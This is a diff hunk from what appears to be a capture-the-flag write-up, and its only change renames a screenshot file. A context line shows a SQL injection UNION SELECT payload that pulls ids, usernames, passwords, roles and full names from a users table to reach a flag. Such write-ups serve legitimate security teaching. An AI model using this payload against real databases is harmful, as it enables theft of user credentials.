@@ -13,4 +13,4 @@ Step by step exfiltration:
 - `0 UNION SELECT 1,(SELECT group_concat(id||':'||username||':'||password||':'||role||':'||full_name,';') FROM users),5,4,5,6,7--`
 
 After sending the last payload there is a flag in the response.
-![](Images/mednode.png)
+![](Images/mednode-001.png)
